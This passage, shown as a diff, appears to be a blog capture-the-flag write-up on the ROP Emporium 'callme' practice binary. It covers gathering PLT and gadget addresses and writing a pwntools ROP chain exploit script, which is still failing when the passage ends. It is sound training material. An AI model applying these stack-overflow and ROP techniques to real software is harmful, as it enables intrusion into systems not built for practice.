@@ -135,7 +135,7 @@ finding the offset like this:
    To make this setting permanent, add 'set debuginfod enabled off' to .gdbinit.
    (No debugging symbols found in ./callme)
    (gdb) r
-   Starting program: /home/seaver/rop_emporium_all_challenges/03_callme/callme
+   Starting program: /home/------/rop_emporium_all_challenges/03_callme/callme
    [Thread debugging using libthread_db enabled]
    Using host libthread_db library "/nix/store/754mnxiiif3q5jm5qvczm0a0d50bp9zf-glibc-2.44-57/lib/libthread_db.so.1".
    callme by ROP Emporium
@@ -189,3 +189,254 @@ byte sequences. This is what you want for 32-bit architectures, but this is a
 generated a different 70 byte sequence) and performed the lookup with
 `pwn cyclic -l 0x6161616161616166 -n 8`, lo and behold, the true offset was 40.
 
+## Addresses Everywhere
+
+The tools `rabin2` (it ships with `radare2`) and `objdump` give us an abundance
+of function addresses:
+
+```sh
+$ rabin2 -i callme
+nth vaddr      bind   type   lib name
+―――――――――――――――――――――――――――――――――――――
+1   0x004006d0 GLOBAL FUNC       puts
+2   0x004006e0 GLOBAL FUNC       printf
+3   0x004006f0 GLOBAL FUNC       callme_three
+4   0x00400700 GLOBAL FUNC       memset
+5   0x00400710 GLOBAL FUNC       read
+6   ---------- GLOBAL FUNC       __libc_start_main
+7   0x00400720 GLOBAL FUNC       callme_one
+8   ---------- WEAK   NOTYPE     __gmon_start__
+9   0x00400730 GLOBAL FUNC       setvbuf
+10  0x00400740 GLOBAL FUNC       callme_two
+11  0x00400750 GLOBAL FUNC       exit
+```
+
+```sh
+$ rabin2 -R callme
+HINT: Relocs not applied, some references may not resolve: use -e bin.relocs.apply=true
+vaddr      paddr      type   ntype name
+―――――――――――――――――――――――――――――――――――――――
+0x00600ff0 0x00000ff0 SET_64 6     __libc_start_main
+0x00600ff8 0x00000ff8 SET_64 6     __gmon_start__
+0x00601018 0x00001018 SET_64 7     puts
+0x00601020 0x00001020 SET_64 7     printf
+0x00601028 0x00001028 SET_64 7     callme_three
+0x00601030 0x00001030 SET_64 7     memset
+0x00601038 0x00001038 SET_64 7     read
+0x00601040 0x00001040 SET_64 7     callme_one
+0x00601048 0x00001048 SET_64 7     setvbuf
+0x00601050 0x00001050 SET_64 7     callme_two
+0x00601058 0x00001058 SET_64 7     exit
+0x00601070 0x00601070 ADD_64 5     stdout
+```
+
+Which addresses do we want? According to `man rabin2`:
+
+- `-i` Imports (symbols imported from libraries)
+
+- `-R` Relocations
+
+Maybe we want the relocations, because they will have already populated at the
+point we exploit the vulnerable function?
+
+Or perhaps we want to re-use the calls in `usefulFunction()`.
+
+```sh
+$ objdump -d callme | less
+
+00000000004008f2 <usefulFunction>:
+  4008f2:       55                      push   %rbp
+  4008f3:       48 89 e5                mov    %rsp,%rbp
+  4008f6:       ba 06 00 00 00          mov    $0x6,%edx
+  4008fb:       be 05 00 00 00          mov    $0x5,%esi
+  400900:       bf 04 00 00 00          mov    $0x4,%edi
+  400905:       e8 e6 fd ff ff          call   4006f0 <callme_three@plt>
+  40090a:       ba 06 00 00 00          mov    $0x6,%edx
+  40090f:       be 05 00 00 00          mov    $0x5,%esi
+  400914:       bf 04 00 00 00          mov    $0x4,%edi
+  400919:       e8 22 fe ff ff          call   400740 <callme_two@plt>
+  40091e:       ba 06 00 00 00          mov    $0x6,%edx
+  400923:       be 05 00 00 00          mov    $0x5,%esi
+  400928:       bf 04 00 00 00          mov    $0x4,%edi
+  40092d:       e8 ee fd ff ff          call   400720 <callme_one@plt>
+  400932:       bf 01 00 00 00          mov    $0x1,%edi
+  400937:       e8 14 fe ff ff          call   400750 <exit@plt>
+
+000000000040093c <usefulGadgets>:
+  40093c:       5f                      pop    %rdi
+  40093d:       5e                      pop    %rsi
+  40093e:       5a                      pop    %rdx
+  40093f:       c3                      ret
+```
+
+Do we want the function's addresses or addresses of instructions that call them?
+
+Recall the hint from the challenge description:
+
+> If you keep using the call instructions already present in the binary your
+> chains will eventually fail.
+
+That will tentatively eliminate the call instructions in `usefulFunction`. If
+the exploit fails, we can circle back and try them.
+
+I also had a muddled view of the **import** vs. **relocation** addresses we
+obtained from `rabin2`. My prior understanding of the GOT/PLT (Global Offset
+Table and Procedure Linkage Table) was that the `.plt` is an executable, non-
+writable section that jumps to addresses in the `.got.plt`. Assuming lazy
+linking, the dynamic linker `ld.so` resolves symbols (a slow process) when they
+are first encountered, but then patches the `.got.plt` with their actual
+addresses in shared objects. So far so good? But I don't know how the imports
+and relocations reported by `rabin2` interact with the GOT/PLT scheme, so I
+asked an LLM. It sounds like the imports are the addresses of `.plt` stubs and
+the relocations are `.got.plt` addresses.
+
+Consequently, my best guess is that **we want to use the import addresses in our
+ROP chain** because `.got.plt` relocation addresses will get overwritten by the
+dynamic linker. We're standing on shaky ground, but let's give it a shot.
+
+## The Remaining Pieces
+
+### Babes, D00ds, and Their F00d
+
+I didn't find a way to search for non-ASCII byte patterns with `ropper` or
+`rabin2`, but a Google search suggested
+`grep -obUaP "\x48\x89\xe5\x48\x83\xec" ./my_binary`.
+
+I tried to find CAFEBABE, but it doesn't appear to exist in the binary in Big
+or Little Endian form:
+
+```sh
+$ grep -obUaP "\xca\xfe\xba\xbe" ./callme
+$ grep -obUaP "\xbe\xba\xfe\xca" ./callme
+$ echo $?
+1
+```
+
+According to `man grep`, the exit code of 1 indicates "not found" rather than an
+error.
+
+My next working assumption is that the arguments to `callme_one()`, etc. will
+need to be hardcoded into the ROP chain.
+
+### Gadgets in Plain Sight
+
+This challenge is so beginner friendly that I didn't even need `ropper` to find
+gadgets. The call to `obdjump -d callme | less` I used to disassemble
+`usefulFunction` also gave me `usefulGadget` as a bonus.
+
+```txt
+000000000040093c <usefulGadgets>:
+  40093c:       5f                      pop    %rdi
+  40093d:       5e                      pop    %rsi
+  40093e:       5a                      pop    %rdx
+  40093f:       c3                      ret
+```
+
+These are the exact gadgets we need to pass arbitrary arguments to functions in
+accordance with the System V ABI for AMD64. The lone `ret` is also handy in case
+we need to align the stack.
+
+## Chain 1
+
+Here is my first attempt at writing an exploit with the following assumptions:
+
+1. Use the function addresses found with `rabin2 -i`.
+2. Hardcode `D00DF00DD00DF00D`, etc. into the chain; it isn't in the binary.
+3. Don't assume the stack is misaligned, but add `ret` later if you need it.
+
+```python3
+from pwn import *
+
+BINARY = "./callme"
+
+context.binary = BINARY
+context.log_level = "info"
+
+OFFSET = 40
+
+# rabin -i addresses
+CALLME1 = 0x00400720
+CALLME2 = 0x00400740
+CALLME3 = 0x004006f0
+
+POP_RDI = 0x40093c
+POP_RSI = 0x40093d
+POP_RDX = 0x40093e
+RET = 0x40093f
+
+ARG1 = 0xdeadbeefdeadbeef
+ARG2 = 0xcafebabecafebabe
+ARG3 = 0xd00df00dd00df00d
+
+payload = b"A" * OFFSET
+payload += p64(POP_RDI) + p64(ARG1) + p64(POP_RSI) + p64(ARG2) + p64(POP_RDX) + p64(ARG3) + p64(CALLME1) + p64(CALLME2) + p64(CALLME3)
+
+log.info("payload length = %d", len(payload))
+
+io = process(BINARY)
+io.sendafter(b"> ", payload)
+io.interactive()
+```
+
+In theory, this ROP chain will:
+
+1. Pop DEADBEEFDEADBEEF into RDI as the first function argument.
+2. Pop CAFEBABECAFEBABE into RSI as the second function argument.
+3. Pop D00DF00DD00DF00D into RDX as the third function argument.
+4. Call `callme_one()`.
+5. Call `callme_two()` with the same arguments.
+6. Call `callme_three()` with the same arguments.
+7. WIN!
+
+In practice, this ROP chain:
+
+```sh
+$ python3 exploit1.py
+[*] '/home/------/rop_emporium_all_challenges/03_callme/callme'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    RUNPATH:    b'.'
+    Stripped:   No
+[*] payload length = 112
+[+] Starting local process './callme': pid 38658
+[*] Switching to interactive mode
+[*] Process './callme' stopped with exit code 1 (pid 38658)
+Thank you!
+Incorrect parameters
+[*] Got EOF while reading in interactive
+$ exit
+[*] Got EOF while sending in interactive
+```
+
+The exploit script constructed a minimalist payload of 112 bytes. The exploited
+binary politely informed us that we fed it incorrect parameters. The other
+important clue is that it did not crash, so our stack is probably aligned.
+
+## Revised Chains
+
+### Fail Fast, Fail Cheap
+
+Even though we have evidence to believe the stack is aligned, I added a `ret`
+before `callme_one()` simply because it's the easiest thing to try.
+
+Adding `ret` increased the payload size to 120 bytes, but the exit code of 1
+was the same and again no crash. Also no flag.
+
+### Pay Closer Attention to the ABI
+
+Next we look for causes that are non-trivial to correct. Did I make a bad
+assumption that RDI, RSI, and RDX would be preserved across function calls? Yes.
+
+If we revisit `Figure 3.4: Register Usage` on page 23 of the ABI document
+(previously cited in my writeup on the `split` challenge), none of those are
+callee-saved registers. This will make our chain substantially longer.
+
+When I popped the three arguments into place before each of the `callme_xxx()`
+calls, the payload increased to 208 bytes. Alas, still no flag. The exit code
+was still 1 and there was still no segfault.
+
+At this point, blindly throwing a payload that *seems* correct does not cut it.
+We need `gdb` integration to inspect what is really going on under the hood.
